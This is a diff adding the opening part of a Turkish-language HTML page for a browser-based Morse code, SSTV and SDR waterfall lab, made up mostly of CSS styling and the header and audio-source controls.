@@ -1,0 +1,1517 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SECOVVV • Sinyal &amp; Mors / SSTV Pro Laboratuvarı v3</title>
+<style>
+  :root {
+    --bg: #03060b;
+    --chassis: #091019;
+    --panel: #0c1521;
+    --inset: #050a11;
+    --border: #182e46;
+    --border-hi: #274d73;
+    --green: #00ff88;
+    --cyan: #00e5ff;
+    --amber: #ffb300;
+    --red: #ff2e4c;
+    --purple: #b388ff;
+    --text: #e6f2ff;
+    --muted: #7690aa;
+    --mono: 'Consolas', 'JetBrains Mono', 'Fira Code', ui-monospace, monospace;
+  }
+  * { box-sizing: border-box; user-select: none; -webkit-tap-highlight-color: transparent; }
+  input, textarea, .selectable { user-select: text; -webkit-user-select: text; }
+  html, body {
+    margin: 0;
+    min-height: 100vh;
+    background:
+      radial-gradient(circle at 12% 0%, rgba(0, 229, 255, 0.08) 0%, transparent 45%),
+      radial-gradient(circle at 88% 10%, rgba(0, 255, 136, 0.06) 0%, transparent 40%),
+      var(--bg);
+    color: var(--text);
+    font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+  }
+  body {
+    max-width: 1460px;
+    margin: 0 auto;
+    padding: 12px;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+  }
+
+  /* UST AVIONICS / SDR HEADER */
+  .topbar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 10px;
+    background: linear-gradient(180deg, #101c2b 0%, #09111b 100%);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    padding: 10px 14px;
+    box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5), inset 0 1px 0 rgba(255,255,255,0.05);
+  }
+  .topbar.tx-active { border-color: rgba(255, 46, 76, 0.85); box-shadow: 0 0 24px rgba(255, 46, 76, 0.22); }
+  .brand-wrap { display: flex; align-items: center; gap: 11px; }
+  .status-led {
+    width: 14px; height: 14px; border-radius: 50%;
+    background: var(--green);
+    box-shadow: 0 0 10px var(--green), 0 0 20px rgba(0,255,136,0.4);
+    flex-shrink: 0;
+    transition: background 0.15s, box-shadow 0.15s;
+  }
+  .status-led.tx {
+    background: var(--red);
+    box-shadow: 0 0 12px var(--red), 0 0 26px rgba(255,46,76,0.65);
+    animation: blinkTx 0.7s infinite;
+  }
+  .status-led.ext {
+    background: var(--amber);
+    box-shadow: 0 0 12px var(--amber), 0 0 24px rgba(255,179,0,0.55);
+  }
+  @keyframes blinkTx { 0%,100% { opacity: 1; } 50% { opacity: 0.45; } }
+  .brand-title {
+    font-family: var(--mono);
+    font-size: 15px;
+    font-weight: 900;
+    letter-spacing: 1.3px;
+    color: var(--cyan);
+    text-shadow: 0 0 12px rgba(0, 229, 255, 0.35);
+  }
+  .brand-sub {
+    font-family: var(--mono);
+    font-size: 10px;
+    color: var(--muted);
+    letter-spacing: 0.8px;
+  }
+
+  /* ANALOG S-METER */
+  .smeter-wrap {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    background: #04080e;
+    border: 1px solid #1b3650;
+    border-radius: 10px;
+    padding: 4px 10px;
+  }
+  canvas#sMeterCanvas { width: 132px; height: 42px; display: block; }
+  .smeter-readout {
+    font-family: var(--mono);
+    font-size: 10px;
+    color: var(--amber);
+    font-weight: 800;
+    min-width: 54px;
+    text-align: right;
+  }
+
+  .topbar-right { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; }
+  .perf-pill {
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    color: var(--green);
+    background: rgba(0, 255, 136, 0.08);
+    border: 1px solid rgba(0, 255, 136, 0.35);
+    padding: 6px 10px;
+    border-radius: 999px;
+  }
+  .btn-home {
+    text-decoration: none;
+    background: rgba(0, 229, 255, 0.1);
+    color: var(--cyan);
+    border: 1px solid var(--cyan);
+    border-radius: 9px;
+    padding: 7px 12px;
+    font-size: 10.5px;
+    font-weight: 900;
+    font-family: var(--mono);
+    transition: background 0.18s, color 0.18s, box-shadow 0.18s;
+  }
+  .btn-home:hover { background: var(--cyan); color: #041016; box-shadow: 0 0 14px rgba(0,229,255,0.4); }
+
+  /* ANA SDR SPEKTRUM & SELALE DECK */
+  .sdr-deck {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    padding: 10px 12px;
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+    box-shadow: 0 12px 32px rgba(0, 0, 0, 0.45);
+  }
+  .sdr-toolbar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 8px;
+    font-family: var(--mono);
+    font-size: 10.5px;
+  }
+  .sdr-group { display: flex; align-items: center; gap: 6px; flex-wrap: wrap; }
+  .source-btn {
+    background: var(--inset);
+    color: var(--muted);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 6px 10px;
+    font-family: var(--mono);
+    font-size: 10.5px;
+    font-weight: 800;
+    cursor: pointer;
+    transition: all 0.16s;
+  }
+  .source-btn:hover { border-color: var(--cyan); color: var(--text); }
+  .source-btn.active {
+    background: rgba(0, 229, 255, 0.16);
+    border-color: var(--cyan);
+    color: var(--cyan);
+    box-shadow: 0 0 12px rgba(0, 229, 255, 0.2);
+  }
+  .source-btn.ext-on {
+    background: rgba(255, 179, 0, 0.18);
+    border-color: var(--amber);
+    color: var(--amber);
+    box-shadow: 0 0 12px rgba(255, 179, 0, 0.25);
+  }
+  .sdr-select {
+    background: var(--inset);
+    color: var(--cyan);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 5px 8px;
+    font-family: var(--mono);
+    font-size: 10.5px;
+    font-weight: 800;
+    outline: none;
+    cursor: pointer;
+  }
+  /* CANLI MIKROFON DURUM & CIHAZ SECICI BAR */
+  .mic-status-bar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 8px;
+    background: linear-gradient(90deg, rgba(255, 179, 0, 0.09) 0%, rgba(0, 229, 255, 0.06) 100%);
+    border: 1px solid rgba(255, 179, 0, 0.45);
+    border-radius: 10px;
+    padding: 7px 11px;
+    font-family: var(--mono);
+    font-size: 10.5px;
+  }
+  .mic-status-bar.ok {
+    background: linear-gradient(90deg, rgba(0, 255, 136, 0.10) 0%, rgba(0, 229, 255, 0.06) 100%);
+    border-color: rgba(0, 255, 136, 0.55);
+  }
+  .mic-status-bar.err {
+    background: linear-gradient(90deg, rgba(255, 46, 76, 0.14) 0%, rgba(255, 179, 0, 0.06) 100%);
+    border-color: rgba(255, 46, 76, 0.65);
+  }
+  .mic-left {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    flex-wrap: wrap;
+    min-width: 0;
+  }
+  .mic-live-dot {
+    width: 10px; height: 10px; border-radius: 50%;
+    background: var(--amber);
+    box-shadow: 0 0 10px var(--amber);
+    flex-shrink: 0;
+    animation: blinkTx 1.1s infinite;
+  }
+  .mic-status-bar.ok .mic-live-dot {
+    background: var(--green);
+    box-shadow: 0 0 10px var(--green);
+    animation: none;
+  }
+  .mic-status-bar.err .mic-live-dot {
+    background: var(--red);
+    box-shadow: 0 0 10px var(--red);
+  }
+  .mic-vu-wrap {
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    flex: 1;
+    min-width: 170px;
+    max-width: 300px;
+  }
+  .mic-vu-track {
+    flex: 1;
+    height: 10px;
+    background: #03070c;
+    border: 1px solid #1b3650;
+    border-radius: 999px;
+    overflow: hidden;
+    position: relative;
+  }
+  .mic-vu-fill {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, #00e676 0%, #00e5ff 55%, #ffb300 82%, #ff2e4c 100%);
+    transition: width 0.05s linear;
+  }
+  .mic-db-val {
+    font-size: 10px;
+    font-weight: 900;
+    color: var(--cyan);
+    min-width: 48px;
+    text-align: right;
+  }
+  .mic-diag-txt {
+    font-size: 10px;
+    font-weight: 800;
+    color: var(--amber);
+  }
+  .mic-status-bar.ok .mic-diag-txt { color: var(--green); }
+  .mic-status-bar.err .mic-diag-txt { color: #ff6b81; }
+  .sdr-stage {
+    position: relative;
+    background: #02050a;
+    border: 1px solid #18324c;
+    border-radius: 10px;
+    overflow: hidden;
+    display: flex;
+    flex-direction: column;
+    cursor: crosshair;
+  }
+  canvas#spectrumCanvas { width: 100%; height: 108px; display: block; border-bottom: 1px solid rgba(0, 229, 255, 0.22); }
+  canvas#waterfallCanvas { width: 100%; height: 196px; display: block; }
+  .sdr-hud-overlay {
+    position: absolute;
+    top: 6px;
+    left: 10px;
+    right: 10px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    pointer-events: none;
+    font-family: var(--mono);
+    font-size: 10px;
+    gap: 8px;
+    flex-wrap: wrap;
+  }
+  .hud-tag {
+    background: rgba(3, 8, 15, 0.86);
+    border: 1px solid rgba(0, 229, 255, 0.35);
+    color: var(--cyan);
+    padding: 2px 8px;
+    border-radius: 5px;
+    font-weight: 800;
+  }
+  .hud-tag.warn { border-color: rgba(255, 179, 0, 0.6); color: var(--amber); }
+  .hud-tag.ok { border-color: rgba(0, 255, 136, 0.5); color: var(--green); }
+  .hover-tip {
+    position: absolute;
+    bottom: 8px;
+    left: 10px;
+    pointer-events: none;
+    background: rgba(3, 9, 16, 0.88);
+    border: 1px solid rgba(255, 179, 0, 0.5);
+    color: var(--amber);
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    padding: 2px 8px;
+    border-radius: 5px;
+    opacity: 0;
+    transition: opacity 0.12s;
+  }
+  .hover-tip.show { opacity: 1; }
+
+  /* 3 SUTUNLU ANA LABORATUVAR IZGARASI */
+  .lab-grid {
+    display: grid;
+    grid-template-columns: 1.05fr 1.05fr 1.15fr;
+    gap: 10px;
+    flex: 1;
+    min-height: 0;
+  }
+  @media (max-width: 1120px) { .lab-grid { grid-template-columns: 1fr 1fr; } }
+  @media (max-width: 760px) { .lab-grid { grid-template-columns: 1fr; } }
+
+  .card {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    padding: 12px 14px;
+    display: flex;
+    flex-direction: column;
+    gap: 9px;
+    min-width: 0;
+    box-shadow: 0 8px 24px rgba(0,0,0,0.35);
+  }
+  .card-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+    flex-wrap: wrap;
+    border-bottom: 1px solid rgba(25, 48, 72, 0.7);
+    padding-bottom: 7px;
+  }
+  .card-title {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 900;
+    letter-spacing: 0.9px;
+    color: var(--cyan);
+    text-transform: uppercase;
+  }
+  .card-sub-badge {
+    font-family: var(--mono);
+    font-size: 9.5px;
+    font-weight: 800;
+    padding: 2px 7px;
+    border-radius: 5px;
+    background: rgba(0, 255, 136, 0.12);
+    color: var(--green);
+    border: 1px solid rgba(0, 255, 136, 0.3);
+  }
+
+  /* FORM VE BUTONLAR */
+  .hud-textarea {
+    width: 100%;
+    min-height: 68px;
+    resize: vertical;
+    background: var(--inset);
+    border: 1px solid var(--border);
+    border-radius: 9px;
+    padding: 8px 10px;
+    color: var(--text);
+    font-family: var(--mono);
+    font-size: 12.5px;
+    line-height: 1.45;
+    outline: none;
+  }
+  .hud-textarea:focus { border-color: var(--cyan); box-shadow: 0 0 0 2px rgba(0, 229, 255, 0.15); }
+  .preset-row { display: flex; flex-wrap: wrap; gap: 5px; }
+  .chip {
+    background: var(--inset);
+    border: 1px solid #1c354f;
+    color: var(--amber);
+    border-radius: 6px;
+    padding: 3px 8px;
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    cursor: pointer;
+    transition: all 0.15s;
+  }
+  .chip:hover { border-color: var(--amber); background: rgba(255, 179, 0, 0.14); }
+
+  .morse-preview {
+    background: #04080e;
+    border: 1px solid #162c42;
+    border-radius: 9px;
+    padding: 8px 10px;
+    min-height: 52px;
+    max-height: 88px;
+    overflow-y: auto;
+    font-family: var(--mono);
+    font-size: 14px;
+    letter-spacing: 1.4px;
+    line-height: 1.6;
+    color: #5eead4;
+    word-break: break-word;
+  }
+  .morse-preview .sym-active {
+    background: var(--red);
+    color: #fff;
+    border-radius: 4px;
+    padding: 0 4px;
+    box-shadow: 0 0 10px var(--red);
+  }
+  .morse-preview .sym-done { color: var(--green); }
+
+  .slider-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 8px;
+  }
+  .slider-box {
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 6px 9px;
+    display: flex;
+    flex-direction: column;
+    gap: 4px;
+  }
+  .slider-top {
+    display: flex;
+    justify-content: space-between;
+    font-family: var(--mono);
+    font-size: 10px;
+    color: var(--muted);
+    font-weight: 800;
+  }
+  .slider-val { color: var(--cyan); }
+  input[type=range] { width: 100%; accent-color: var(--cyan); cursor: pointer; height: 4px; margin: 2px 0; }
+
+  .btn-row { display: flex; flex-wrap: wrap; gap: 6px; align-items: center; }
+  .btn {
+    border: none;
+    border-radius: 8px;
+    padding: 8px 12px;
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 900;
+    cursor: pointer;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 5px;
+    transition: transform 0.08s, opacity 0.16s, background 0.16s;
+  }
+  .btn:active { transform: scale(0.97); }
+  .btn:disabled { opacity: 0.4; cursor: not-allowed; }
+  .btn-tx { background: var(--green); color: #03150b; flex: 1; }
+  .btn-tx.sending, .btn.sending { background: var(--red); color: #fff; border-color: var(--red); }
+  .btn-cyan { background: rgba(0, 229, 255, 0.14); color: var(--cyan); border: 1px solid rgba(0, 229, 255, 0.5); }
+  .btn-cyan:hover { background: var(--cyan); color: #031016; }
+  .btn-amber { background: rgba(255, 179, 0, 0.14); color: var(--amber); border: 1px solid rgba(255, 179, 0, 0.5); }
+  .btn-amber:hover { background: var(--amber); color: #080c12; }
+  .btn-ghost { background: var(--inset); color: var(--muted); border: 1px solid var(--border); padding: 6px 9px; font-size: 10px; }
+  .btn-ghost:hover { border-color: var(--cyan); color: var(--text); }
+
+  /* INTERAKTIF TELGRAF MANIPLE PADI */
+  .keyer-pad {
+    background: linear-gradient(180deg, #132234 0%, #09121d 100%);
+    border: 2px solid #224466;
+    border-radius: 12px;
+    padding: 12px;
+    text-align: center;
+    cursor: pointer;
+    position: relative;
+    transition: all 0.07s;
+    box-shadow: inset 0 1px 0 rgba(255,255,255,0.08), 0 4px 12px rgba(0,0,0,0.4);
+  }
+  .keyer-pad:hover { border-color: var(--amber); }
+  .keyer-pad.down {
+    background: linear-gradient(180deg, rgba(255, 46, 76, 0.35) 0%, rgba(255, 179, 0, 0.2) 100%);
+    border-color: var(--red);
+    box-shadow: 0 0 22px rgba(255, 46, 76, 0.45), inset 0 0 14px rgba(255, 46, 76, 0.35);
+    transform: translateY(1px);
+  }
+  .keyer-title { font-family: var(--mono); font-size: 12px; font-weight: 900; color: var(--amber); letter-spacing: 1px; }
+  .keyer-sub { font-family: var(--mono); font-size: 9.5px; color: var(--muted); margin-top: 3px; }
+
+  /* RX DECODER EKRANI */
+  .rx-telemetry {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 6px;
+  }
+  .rx-stat {
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 6px 4px;
+    text-align: center;
+    font-family: var(--mono);
+  }
+  .rx-stat-val { font-size: 13px; font-weight: 900; color: var(--green); }
+  .rx-stat-lbl { font-size: 8.5px; color: var(--muted); margin-top: 2px; }
+
+  .rx-terminal {
+    flex: 1;
+    min-height: 122px;
+    max-height: 180px;
+    background: #03070b;
+    border: 1px solid #17344a;
+    border-radius: 10px;
+    padding: 10px;
+    overflow-y: auto;
+    font-family: var(--mono);
+    font-size: 14px;
+    font-weight: 700;
+    line-height: 1.55;
+    color: var(--green);
+    text-shadow: 0 0 8px rgba(0, 255, 136, 0.3);
+    word-break: break-word;
+    box-shadow: inset 0 0 18px rgba(0,0,0,0.85);
+  }
+  .rx-live-buf {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 5px 10px;
+    font-family: var(--mono);
+    font-size: 12px;
+  }
+  .rx-tone-led {
+    width: 10px; height: 10px; border-radius: 50%;
+    background: #1d2d3d;
+    display: inline-block;
+    margin-right: 6px;
+    transition: background 0.05s;
+  }
+  .rx-tone-led.on { background: var(--green); box-shadow: 0 0 10px var(--green); }
+
+  .dropzone {
+    border: 1.5px dashed #24486b;
+    border-radius: 10px;
+    background: rgba(0, 229, 255, 0.04);
+    padding: 9px 10px;
+    text-align: center;
+    font-family: var(--mono);
+    font-size: 10.5px;
+    color: var(--muted);
+    cursor: pointer;
+    transition: all 0.18s;
+  }
+  .dropzone:hover, .dropzone.dragover {
+    border-color: var(--cyan);
+    background: rgba(0, 229, 255, 0.12);
+    color: var(--text);
+  }
+
+  /* SAG MODUL SEKMELERI (6 MODUL: 3x2 PRO IZGARA) */
+  .sub-tabs {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 4px;
+  }
+  .source-btn.rec-on {
+    background: rgba(255, 46, 76, 0.25);
+    border-color: var(--red);
+    color: #fff;
+    box-shadow: 0 0 14px rgba(255, 46, 76, 0.45);
+    animation: blinkTx 0.9s infinite;
+  }
+  canvas#scopeCanvas {
+    width: 100%;
+    height: 44px;
+    display: block;
+    border-top: 1px solid rgba(0, 229, 255, 0.22);
+    background: #02060b;
+  }
+  .iambic-row {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 6px;
+  }
+  .iambic-paddle {
+    background: linear-gradient(180deg, #0f1d2e 0%, #070e17 100%);
+    border: 1.5px solid #204060;
+    border-radius: 9px;
+    padding: 8px 6px;
+    text-align: center;
+    font-family: var(--mono);
+    font-size: 10.5px;
+    font-weight: 900;
+    color: var(--cyan);
+    cursor: pointer;
+    transition: all 0.06s;
+  }
+  .iambic-paddle:hover { border-color: var(--cyan); }
+  .iambic-paddle.down {
+    background: rgba(0, 229, 255, 0.28);
+    border-color: var(--green);
+    color: #fff;
+    box-shadow: 0 0 16px rgba(0, 255, 136, 0.4);
+    transform: translateY(1px);
+  }
+  .sstv-overlay-bar {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 4px 8px;
+    font-family: var(--mono);
+    font-size: 9.5px;
+  }
+  .sstv-gallery-wrap {
+    background: #03070c;
+    border: 1px solid #162c42;
+    border-radius: 8px;
+    padding: 5px 7px;
+    display: flex;
+    flex-direction: column;
+    gap: 5px;
+  }
+  .sstv-gallery {
+    display: flex;
+    gap: 6px;
+    overflow-x: auto;
+    padding-bottom: 2px;
+  }
+  .sstv-thumb {
+    flex: 0 0 auto;
+    width: 74px;
+    background: #09131f;
+    border: 1px solid #1e3b56;
+    border-radius: 6px;
+    padding: 3px;
+    cursor: pointer;
+    text-align: center;
+    font-family: var(--mono);
+    font-size: 8px;
+    color: var(--cyan);
+    transition: border-color 0.15s;
+  }
+  .sstv-thumb:hover { border-color: var(--green); }
+  .sstv-thumb img { width: 100%; height: 48px; object-fit: cover; border-radius: 3px; display: block; margin-bottom: 2px; }
+  .dtmf-grid {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 5px;
+  }
+  .dtmf-btn {
+    background: linear-gradient(180deg, #112031 0%, #08101a 100%);
+    border: 1px solid #214060;
+    border-radius: 8px;
+    padding: 7px 4px;
+    font-family: var(--mono);
+    cursor: pointer;
+    text-align: center;
+    color: var(--text);
+    transition: all 0.07s;
+  }
+  .dtmf-btn:hover { border-color: var(--cyan); }
+  .dtmf-btn.down {
+    background: rgba(0, 229, 255, 0.25);
+    border-color: var(--green);
+    box-shadow: 0 0 12px rgba(0, 255, 136, 0.35);
+    transform: translateY(1px);
+  }
+  .dtmf-k { display: block; font-size: 13px; font-weight: 900; color: var(--amber); }
+  .dtmf-f { display: block; font-size: 8px; color: var(--muted); }
+  .koch-diff {
+    background: #03070b;
+    border: 1px solid #17344a;
+    border-radius: 8px;
+    padding: 8px;
+    font-family: var(--mono);
+    font-size: 12px;
+    line-height: 1.5;
+    min-height: 54px;
+    word-break: break-word;
+  }
+  .k-ok { color: var(--green); font-weight: 900; }
+  .k-err { color: var(--red); font-weight: 900; text-decoration: underline; }
+  .qso-img {
+    display: block;
+    max-width: 150px;
+    max-height: 112px;
+    border-radius: 5px;
+    border: 1px solid var(--cyan);
+    margin-top: 4px;
+    cursor: pointer;
+  }
+  .room-bar {
+    display: flex;
+    gap: 6px;
+    align-items: center;
+    flex-wrap: wrap;
+  }
+  .hud-input {
+    flex: 1;
+    min-width: 72px;
+    background: var(--inset);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 7px 9px;
+    color: var(--text);
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 800;
+    outline: none;
+  }
+  .hud-input:focus { border-color: var(--cyan); }
+  .room-status-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 6px;
+  }
+  .station-box {
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 6px 8px;
+    font-family: var(--mono);
+    font-size: 10px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+  }
+  .station-box.tx-on {
+    border-color: var(--red);
+    background: rgba(255, 46, 76, 0.14);
+    box-shadow: 0 0 12px rgba(255, 46, 76, 0.25);
+  }
+  .st-dot {
+    width: 8px; height: 8px; border-radius: 50%;
+    background: #33485e; flex-shrink: 0;
+  }
+  .st-dot.online { background: var(--green); box-shadow: 0 0 7px var(--green); }
+  .st-dot.tx { background: var(--red); box-shadow: 0 0 9px var(--red); }
+  .qso-log {
+    flex: 1;
+    min-height: 112px;
+    max-height: 155px;
+    background: #03070b;
+    border: 1px solid #17344a;
+    border-radius: 9px;
+    padding: 7px 9px;
+    overflow-y: auto;
+    font-family: var(--mono);
+    font-size: 10.5px;
+    line-height: 1.5;
+    color: var(--text);
+    user-select: text;
+    -webkit-user-select: text;
+  }
+  .qso-line { margin-bottom: 3px; word-break: break-word; }
+  .qso-t { color: #546e87; margin-right: 4px; }
+  .qso-call-me { color: var(--cyan); font-weight: 900; }
+  .qso-call-peer { color: var(--amber); font-weight: 900; }
+  .qso-sys { color: var(--muted); font-size: 9.5px; }
+  .sstv-mode-bar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+    flex-wrap: wrap;
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 5px 8px;
+    font-family: var(--mono);
+    font-size: 10px;
+  }
+  .vis-badge {
+    background: rgba(0, 229, 255, 0.14);
+    border: 1px solid rgba(0, 229, 255, 0.45);
+    color: var(--cyan);
+    padding: 2px 6px;
+    border-radius: 5px;
+    font-weight: 900;
+    font-size: 9.5px;
+  }
+  .sub-tab {
+    background: var(--inset);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 7px 4px;
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 900;
+    color: var(--muted);
+    cursor: pointer;
+    text-align: center;
+    transition: all 0.16s;
+  }
+  .sub-tab:hover { border-color: var(--cyan); color: var(--text); }
+  .sub-tab.active {
+    background: rgba(0, 229, 255, 0.16);
+    border-color: var(--cyan);
+    color: var(--cyan);
+  }
+  .sub-pane { display: flex; flex-direction: column; gap: 8px; flex: 1; min-height: 0; }
+  .hidden { display: none !important; }
+
+  /* SSTV CANVAS ALANI */
+  .sstv-pair {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 8px;
+  }
+  .sstv-screen-box {
+    background: #03060a;
+    border: 1px solid #1b3650;
+    border-radius: 9px;
+    padding: 6px;
+    display: flex;
+    flex-direction: column;
+    gap: 4px;
+    align-items: center;
+  }
+  .sstv-label {
+    font-family: var(--mono);
+    font-size: 9.5px;
+    font-weight: 900;
+    color: var(--cyan);
+    width: 100%;
+    display: flex;
+    justify-content: space-between;
+  }
+  .sstv-canvas {
+    display: block;
+    width: 100%;
+    height: auto;
+    aspect-ratio: 4 / 3;
+    background: #050a10;
+    border-radius: 5px;
+    image-rendering: auto;
+    border: 1px solid #122334;
+  }
+  .sstv-progress {
+    width: 100%;
+    height: 6px;
+    background: #071019;
+    border-radius: 999px;
+    overflow: hidden;
+    border: 1px solid #162b40;
+  }
+  .sstv-progress-bar {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, var(--green), var(--cyan));
+    transition: width 0.1s linear;
+  }
+
+  /* HAVACILIK FONETIK KARTLARI */
+  .phonetic-grid {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 5px;
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 9px;
+    padding: 8px;
+    max-height: 170px;
+    overflow-y: auto;
+  }
+  .ph-card {
+    background: #0e1a29;
+    border: 1px solid #1f3b58;
+    border-radius: 7px;
+    padding: 4px 7px;
+    font-family: var(--mono);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    min-width: 56px;
+    cursor: pointer;
+    transition: border-color 0.15s, transform 0.1s;
+  }
+  .ph-card:hover { border-color: var(--amber); transform: translateY(-1px); }
+  .ph-char { font-size: 12px; font-weight: 900; color: var(--amber); }
+  .ph-word { font-size: 9.5px; font-weight: 800; color: var(--text); }
+  .ph-morse { font-size: 9px; color: var(--cyan); }
+  .qcode-list {
+    display: grid;
+    grid-template-columns: repeat(2, 1fr);
+    gap: 5px;
+    max-height: 135px;
+    overflow-y: auto;
+  }
+  .qcode-item {
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 7px;
+    padding: 5px 7px;
+    font-family: var(--mono);
+    font-size: 10px;
+    cursor: pointer;
+    display: flex;
+    justify-content: space-between;
+    gap: 6px;
+  }
+  .qcode-item:hover { border-color: var(--green); }
+  .qcode-key { color: var(--green); font-weight: 900; }
+  .qcode-desc { color: var(--muted); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+  /* DSP TOGGLE & DIAGNOSTIC LOG */
+  .toggle-row {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    background: var(--inset);
+    border: 1px solid #16293d;
+    border-radius: 8px;
+    padding: 7px 10px;
+    font-family: var(--mono);
+    font-size: 10.5px;
+    cursor: pointer;
+  }
+  .diag-box {
+    background: #03070b;
+    border: 1px solid #17344a;
+    border-radius: 8px;
+    padding: 8px;
+    font-family: var(--mono);
+    font-size: 10px;
+    line-height: 1.5;
+    color: var(--cyan);
+    max-height: 130px;
+    overflow-y: auto;
+  }
+  .diag-pass { color: var(--green); font-weight: 800; }
+  .diag-warn { color: var(--amber); font-weight: 800; }
+
+  /* TOAST */
+  .toast {
+    position: fixed;
+    bottom: 18px;
+    right: 18px;
+    background: rgba(6, 14, 24, 0.96);
+    color: var(--cyan);
+    border: 1px solid var(--cyan);
+    box-shadow: 0 0 20px rgba(0, 229, 255, 0.3);
+    padding: 9px 14px;
+    border-radius: 9px;
+    font-family: var(--mono);
+    font-size: 11.5px;
+    font-weight: 800;
+    opacity: 0;
+    pointer-events: none;
+    transform: translateY(10px);
+    transition: opacity 0.22s, transform 0.22s;
+    z-index: 999;
+    max-width: 92vw;
+  }
+  .toast.show { opacity: 1; transform: translateY(0); }
+</style>
+</head>
+<body>
+
+  
+  <header id="topBar" class="topbar">
+    <div class="brand-wrap">
+      <div id="mainLed" class="status-led"></div>
+      <div>
+        <div class="brand-title">SECOVVV // SİNYAL &amp; MORS / SSTV LAB</div>
+        <div class="brand-sub">HD 8192-FFT ŞELALE • CW TX/RX • ROBOT 36 / MARTIN M1 SSTV • 2P ONLİNE QSO</div>
+      </div>
+    </div>
+
+    <div class="smeter-wrap" title="Canlı Sinyal Gücü (S-Meter)">
+      <canvas id="sMeterCanvas" width="264" height="84"></canvas>
+      <div id="sMeterText" class="smeter-readout">S0<br>-120 dBm</div>
+    </div>
+
+    <div class="topbar-right">
+      <div id="perfPill" class="perf-pill">HD SDR • 8192 FFT</div>
+      <a class="btn-home" href="index.html">⟵ ANASAYFAYA DÖN</a>
+    </div>
+  </header>
+
+  
+  <section class="sdr-deck">
+    <div class="sdr-toolbar">
+      <div class="sdr-group">
+        <button id="srcLoopBtn" class="source-btn active" onclick="setInputSource('loopback')" title="Kendi yazdığın Mors / SSTV / Maniple sinyalini dinler">🔁 DÂHİLİ</button>
+        <button id="srcTabBtn" class="source-btn" onclick="setInputSource('tab')" title="YouTube, WebSDR, KiwiSDR veya başka bir sekmenin/sistemin sesini kayıpsız yakala!">🖥️ SEKME / SİSTEM SESİ</button>
+        <button id="srcMicBtn" class="source-btn" onclick="setInputSource('mic')" title="Dışarıdan (telsiz/telefon hoparlörü) gelen sesi mikrofondan dinle">🎤 MİKROFON</button>
+        <button id="srcFileBtn" class="source-btn" onclick="document.getElementById('audioFileInput').click()" title="Bilgisayardaki .wav/.mp3/.ogg Mors veya SSTV kaydını yükle">📁 DOSYA</button>
+        <button id="btnRecWav" class="source-btn" onclick="toggleLiveRec()" title="Şelaleden geçen canlı sesi (Mikrofon, Sekme veya Maniple) WAV olarak kaydet">🔴 REC</button>
+        <input id="audioFileInput" type="file" accept="audio/*" class="hidden" onchange="handleAudioFileUpload(event)">
+      </div>
+
+      <div class="sdr-group">
+        <label style="color:var(--muted);">PALET:</label>
+        <select id="colormapSel" class="sdr-select" onchange="setColormap(this.value)">
+          <option value="websdr">SDR# KLASİK</option>
+          <option value="phosphor">FOSFOR YEŞİL</option>
+          <option value="thermal">TERMAL AMBER</option>
